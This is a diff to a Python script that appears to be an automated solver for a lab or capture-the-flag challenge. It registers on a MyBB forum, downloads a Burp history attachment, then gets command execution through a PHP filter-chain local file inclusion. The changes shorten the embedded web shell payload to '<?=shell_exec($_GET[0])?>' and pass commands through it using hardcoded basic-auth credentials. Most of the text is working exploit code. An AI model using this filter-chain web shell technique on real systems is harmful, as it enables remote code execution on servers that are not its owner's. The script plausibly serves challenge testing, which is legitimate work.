@@ -96,21 +96,29 @@ def get_role_token() -> str:
     check(page.status_code == 200, "MyBB registration page is available")
     parser = Inputs()
     parser.feed(page.text)
+    if "agree" in parser.values:
+        agreement_fields = dict(parser.values)
+        agreement_fields.update({"action": "register", "step": "agreement"})
+        page = forum.post(FORUM + "/member.php", data=agreement_fields, timeout=15, allow_redirects=True)
+        check(page.status_code == 200 and "regsubmit" in page.text, "MyBB terms agreement opens the registration form")
+        parser = Inputs()
+        parser.feed(page.text)
     username = "forum_" + secrets.token_hex(4)
     password = "Forum-CI-" + secrets.token_urlsafe(10)
     email = username + "@example.test"
     fields = dict(parser.values)
     fields.update({
         "action": "do_register",
+        "step": "registration",
         "username": username,
         "password": password,
         "password2": password,
         "email": email,
         "email2": email,
-        "acceptterms": "1",
+        "regsubmit": fields.get("regsubmit", "Submit Registration"),
     })
     registered = forum.post(FORUM + "/member.php", data=fields, timeout=20, allow_redirects=True)
-    check(registered.status_code == 200, "MyBB registration request completes")
+    check(registered.status_code == 200 and bool(forum.cookies.get("mybbuser")), "MyBB registration creates and authenticates a member")
     login_page = forum.get(FORUM + "/member.php?action=login", timeout=15)
     login_parser = Inputs()
     login_parser.feed(login_page.text)
@@ -134,7 +142,7 @@ def get_role_token() -> str:
                 break
     check(attachment_id is not None, "API investigation thread exposes its real MyBB attachment")
     attachment = forum.get(FORUM + "/attachment.php?aid=" + attachment_id, timeout=15)
-    check(attachment.status_code == 200 and b"<items" in attachment.content, "Registered employee can download the Burp history")
+    check(attachment.status_code == 200 and b"<items" in attachment.content, f"Registered employee can download the Burp history (HTTP {attachment.status_code}; body={attachment.text[:240]!r})")
     export = ET.fromstring(attachment.content)
     for request_node in export.findall(".//request"):
         if not request_node.text:
@@ -236,17 +244,17 @@ FILTER_CHAIN = None
 def run_www_command(session_id: str, command: str) -> str:
     global FILTER_CHAIN
     if FILTER_CHAIN is None:
-        code = "<?php echo shell_exec($_GET['cmd']); ?>"
+        code = "<?=shell_exec($_GET[0])?>"
         encoded = base64.b64encode(code.encode()).decode().replace("=", "")
         FILTER_CHAIN = generate_filter_chain(encoded)
     response = requests.get(
         DEVELOPERS + "/index.php",
-        params={"page": FILTER_CHAIN, "cmd": command},
+        params={"page": FILTER_CHAIN, "0": command},
         auth=("developers_group", "r0cket"),
         cookies={"PHPSESSID": session_id},
         timeout=40
     )
-    check(response.status_code == 200, "PHP filter-chain include request returns normally")
+    check(response.status_code == 200, f"PHP filter-chain include request returns HTTP {response.status_code}: {response.text[:500]!r}")
     return response.text
 
 
